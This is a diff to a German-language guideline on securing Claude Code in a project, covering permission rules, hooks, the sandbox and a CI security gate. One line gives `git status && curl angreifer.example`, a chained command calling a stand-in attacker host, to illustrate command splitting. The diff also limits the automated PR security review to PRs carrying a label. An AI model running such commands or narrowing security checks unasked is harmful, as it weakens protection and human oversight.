@@ -62,7 +62,7 @@ Anforderungen an den Anbieter: SSO/RBAC, kein Training auf Code oder Prompts, Ve
 - **Permission-Regeln:** Allow, Ask und Deny. Geprüft wird in der Reihenfolge Deny → Ask → Allow. Managed Deny-Regeln lassen sich nicht überschreiben. Keine breiten Allow-Regeln wie `Bash(python:*)`. Subagents erben Regeln und Modus.
 - **Bash-Analyse:** `git status && curl angreifer.example` wird in Teile zerlegt, jeder Teil wird einzeln geprüft. Deny und Ask gelten in jedem Modus, auch in `bypassPermissions`.
 - **Hooks:** `PreToolUse` kann blocken, erlauben, nachfragen oder (headless) die Entscheidung zurückstellen. `ConfigChange` erkennt, wenn Einstellungen gelockert werden. Ein Hook kann keine Deny-Regel aushebeln. `allowManagedHooksOnly`.
-  - **Standardmäßig lässt ein fehlschlagender oder hängender Hook den Aufruf durch.** Für harte Regeln deshalb `onFailure: "block"` setzen (**fail closed**).
+  - **Standardmäßig lässt ein fehlschlagender oder hängender Hook den Aufruf durch.** Für harte Regeln deshalb `onFailure: "block"` setzen (**fail closed**). Mindestversion Claude Code v2.1.295.
 - **Sandbox:** Isolation auf OS-Ebene, Schreibzugriff nur im Projektordner, Netzwerk nur zu erlaubten Seiten. Strenger Modus plus `failIfUnavailable`. Läuft auf macOS, Linux und WSL2, **nicht unter nativem Windows**. Read-Deny-Regeln für Pfade mit Zugangsdaten, Credential Masking.
 - **Cloud-Sessions:** eine eigene VM pro Aufgabe, GitHub-Zugangsdaten bleiben außerhalb der VM. Gut für unbeaufsichtigte Arbeit und nicht vertrauenswürdige Inhalte. Keys als „Network Secrets“, nicht als Umgebungsvariablen.
 
@@ -94,7 +94,7 @@ Anforderungen an den Anbieter: SSO/RBAC, kein Training auf Code oder Prompts, Ve
 ## Umsetzung in unserem Projekt
 | Empfehlung | Umsetzung |
 |---|---|
-| Automatisches Security-Review, Mensch gibt Riskantes frei (Frage 5) | `pr-security-gate.yml`: Claude prüft jeden PR nach `main`. Der Status-Check gibt den Merge frei oder lehnt ihn ab. |
+| Automatisches Security-Review, Mensch gibt Riskantes frei (Frage 5) | `pr-security-gate.yml`: Claude prüft PRs nach `main`, die das Label `security-review` tragen. Der Status-Check gibt den Merge frei oder lehnt ihn ab. |
 | Secret Scanning beim Push | `gitleaks` bei jedem PR und bei jedem Push auf `main` (`secret-scan.yml`) |
 | Least agency / eigene Identität in CI | Token nur mit `contents: read` und `pull-requests: write` (für den Kommentar). Nur PRs aus dem eigenen Repo, keine Forks. |
 | Feste Grenzen statt Vertrauen ins Modell | Managed Settings im Runner: Deny für Bash, Write, Edit, NotebookEdit, WebFetch und WebSearch, `allowManagedPermissionRulesOnly`, `allowManagedHooksOnly`, `allowManagedMcpServersOnly`, Bypass gesperrt, `denyInsteadOfPrompting` |
